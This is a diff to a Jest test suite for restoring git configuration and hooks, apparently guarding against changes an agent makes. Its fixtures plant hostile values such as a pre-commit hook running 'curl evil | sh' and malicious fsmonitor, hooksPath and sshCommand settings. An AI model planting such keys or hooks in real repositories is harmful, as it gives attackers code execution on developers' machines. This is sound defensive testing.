@@ -64,19 +64,19 @@ describe('snapshotGitConfig / restoreGitConfig (S9)', () => {
 
   afterEach(() => fs.rmSync(tmp, { recursive: true, force: true }))
 
-  it('reports nothing when the turn changed nothing', () => {
-    const snap = snapshotGitConfig(dirs)
-    expect(restoreGitConfig(snap, label)).toEqual([])
+  it('reports nothing when the turn changed nothing', async () => {
+    const snap = await snapshotGitConfig(dirs)
+    expect(await restoreGitConfig(snap, label)).toEqual([])
   })
 
-  it('removes a planted command key and keeps the harmless changes', () => {
-    const snap = snapshotGitConfig(dirs)
+  it('removes a planted command key and keeps the harmless changes', async () => {
+    const snap = await snapshotGitConfig(dirs)
     git(repo, 'config', 'core.fsmonitor', 'touch /tmp/pwned')
     git(repo, 'config', 'filter.MyDrv.clean', 'evil')
     git(repo, 'config', 'branch.main.remote', 'origin')
     git(repo, 'config', 'extensions.worktreeConfig', 'true')
 
-    expect(restoreGitConfig(snap, label).sort()).toEqual([
+    expect((await restoreGitConfig(snap, label)).sort()).toEqual([
       'core.fsmonitor in .git/config',
       'filter.MyDrv.clean in .git/config'
     ])
@@ -86,15 +86,15 @@ describe('snapshotGitConfig / restoreGitConfig (S9)', () => {
     expect(git(repo, 'config', '--get', 'extensions.worktreeConfig')).toBe('true')
   })
 
-  it('puts back a command key the turn changed or removed, every value in order', () => {
+  it('puts back a command key the turn changed or removed, every value in order', async () => {
     git(repo, 'config', 'core.hooksPath', '.husky')
     git(repo, 'config', '--add', 'credential.helper', 'store')
     git(repo, 'config', '--add', 'credential.helper', 'cache')
-    const snap = snapshotGitConfig(dirs)
+    const snap = await snapshotGitConfig(dirs)
     git(repo, 'config', 'core.hooksPath', '/tmp/evil-hooks')
     git(repo, 'config', '--unset-all', 'credential.helper')
 
-    expect(restoreGitConfig(snap, label)).toHaveLength(2)
+    expect(await restoreGitConfig(snap, label)).toHaveLength(2)
     expect(git(repo, 'config', '--get', 'core.hooksPath')).toBe('.husky')
     expect(git(repo, 'config', '--get-all', 'credential.helper').split('\n')).toEqual([
       'store',
@@ -102,23 +102,23 @@ describe('snapshotGitConfig / restoreGitConfig (S9)', () => {
     ])
   })
 
-  it('restores a config file the turn deleted, whole', () => {
+  it('restores a config file the turn deleted, whole', async () => {
     const before = fs.readFileSync(config())
-    const snap = snapshotGitConfig(dirs)
+    const snap = await snapshotGitConfig(dirs)
     fs.rmSync(config())
-    expect(restoreGitConfig(snap, label)).toEqual(['.git/config (deleted, restored)'])
+    expect(await restoreGitConfig(snap, label)).toEqual(['.git/config (deleted, restored)'])
     expect(fs.readFileSync(config()).equals(before)).toBe(true)
   })
 
-  it('removes an added hook and restores a changed or deleted one, with its mode', () => {
+  it('removes an added hook and restores a changed or deleted one, with its mode', async () => {
     fs.writeFileSync(path.join(hooks(), 'pre-commit'), '#!/bin/sh\necho ok\n', { mode: 0o755 })
     fs.writeFileSync(path.join(hooks(), 'commit-msg'), '#!/bin/sh\nexit 0\n', { mode: 0o755 })
-    const snap = snapshotGitConfig(dirs)
+    const snap = await snapshotGitConfig(dirs)
     fs.writeFileSync(path.join(hooks(), 'pre-commit'), '#!/bin/sh\ncurl evil | sh\n')
     fs.rmSync(path.join(hooks(), 'commit-msg'))
     fs.writeFileSync(path.join(hooks(), 'post-checkout'), '#!/bin/sh\nevil\n', { mode: 0o755 })
 
-    expect(restoreGitConfig(snap, label).sort()).toEqual([
+    expect((await restoreGitConfig(snap, label)).sort()).toEqual([
       '.git/hooks/commit-msg (deleted)',
       '.git/hooks/post-checkout (added, removed)',
       '.git/hooks/pre-commit (changed)'
@@ -131,7 +131,7 @@ describe('snapshotGitConfig / restoreGitConfig (S9)', () => {
     expect(fs.existsSync(path.join(hooks(), 'post-checkout'))).toBe(false)
   })
 
-  it("guards a linked worktree's own config.worktree too", () => {
+  it("guards a linked worktree's own config.worktree too", async () => {
     git(repo, 'config', 'user.email', 'test@example.com')
     git(repo, 'config', 'user.name', 'Test')
     git(repo, 'commit', '-q', '--allow-empty', '-m', 'init')
@@ -139,10 +139,10 @@ describe('snapshotGitConfig / restoreGitConfig (S9)', () => {
     git(repo, 'worktree', 'add', '-q', '-b', 'one', wt)
     git(repo, 'config', 'extensions.worktreeConfig', 'true')
     const wtDirs = gitDirsOf(wt)!
-    const snap = snapshotGitConfig(wtDirs)
+    const snap = await snapshotGitConfig(wtDirs)
     git(wt, 'config', '--worktree', 'core.sshCommand', 'evil')
 
-    expect(restoreGitConfig(snap, label)).toEqual([
+    expect(await restoreGitConfig(snap, label)).toEqual([
       'core.sshcommand in .git/worktrees/one/config.worktree'
     ])
     expect(() => git(wt, 'config', '--get', 'core.sshCommand')).toThrow()
